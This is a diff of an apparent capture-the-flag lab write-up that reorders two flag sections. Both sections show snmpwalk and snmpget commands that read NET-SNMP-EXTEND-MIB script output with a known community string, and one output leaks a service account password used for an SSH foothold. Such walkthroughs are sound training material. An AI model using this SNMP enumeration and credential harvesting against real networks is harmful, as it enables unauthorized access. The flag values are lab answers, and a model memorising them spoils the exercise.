@@ -58,29 +58,13 @@ unlisted switches reachable via this agent's own extend scripts, see
 That line is also the pointer to the next step: this agent exposes
 extend scripts over `NET-SNMP-EXTEND-MIB`.
 
-## Flag 4 -- the "backup" extend script (+ a leaked credential)
+## Flag 4 -- the "inventory" extend script
 
 ```
 $ snmpwalk -v2c -c fleetops 127.0.0.1 1.3.6.1.4.1.8072.1.3
 NET-SNMP-EXTEND-MIB::nsExtendCommand."backup" = STRING: /opt/switchyard/snmp-extend-backup.sh
 NET-SNMP-EXTEND-MIB::nsExtendCommand."inventory" = STRING: /opt/switchyard/snmp-extend-inventory.sh
 ...
-NET-SNMP-EXTEND-MIB::nsExtendOutputFull."backup" = STRING: # core-sw-01-backup.cfg -- last known-good config backup
-# Backup flag: HLC{fbcaef5969}
-[management]
-account = svc_netops
-# TODO: rotate before go-live. Nobody ever did.
-password = Fathom-Net2024!
-notes = Same account, same password, used for interactive SSH login
-        on the switchyard management host itself -- against policy.
-```
-
-Flag 4, plus the credential (`svc_netops` / `Fathom-Net2024!`) that
-gets you everything else.
-
-## Flag 5 -- the "inventory" extend script
-
-```
 $ snmpget -v2c -c fleetops -Oqv 127.0.0.1 NET-SNMP-EXTEND-MIB::nsExtendOutputFull.\"inventory\"
 Fathomline Shipping -- Switchyard Inventory (via NET-SNMP-EXTEND-MIB)
 ======================================================================
@@ -91,6 +75,23 @@ Reachable switches on this agent's management segment:
 
 Inventory flag: HLC{a97662e71f}
 ```
+
+## Flag 5 -- the "backup" extend script (+ a leaked credential)
+
+```
+$ snmpget -v2c -c fleetops -Oqv 127.0.0.1 NET-SNMP-EXTEND-MIB::nsExtendOutputFull.\"backup\"
+# core-sw-01-backup.cfg -- last known-good config backup
+# Backup flag: HLC{fbcaef5969}
+[management]
+account = svc_netops
+# TODO: rotate before go-live. Nobody ever did.
+password = Fathom-Net2024!
+notes = Same account, same password, used for interactive SSH login
+        on the switchyard management host itself -- against policy.
+```
+
+Flag 5, plus the credential (`svc_netops` / `Fathom-Net2024!`) that
+gets you everything else.
 
 ## Flags 6 and 7 -- SSH foothold
 
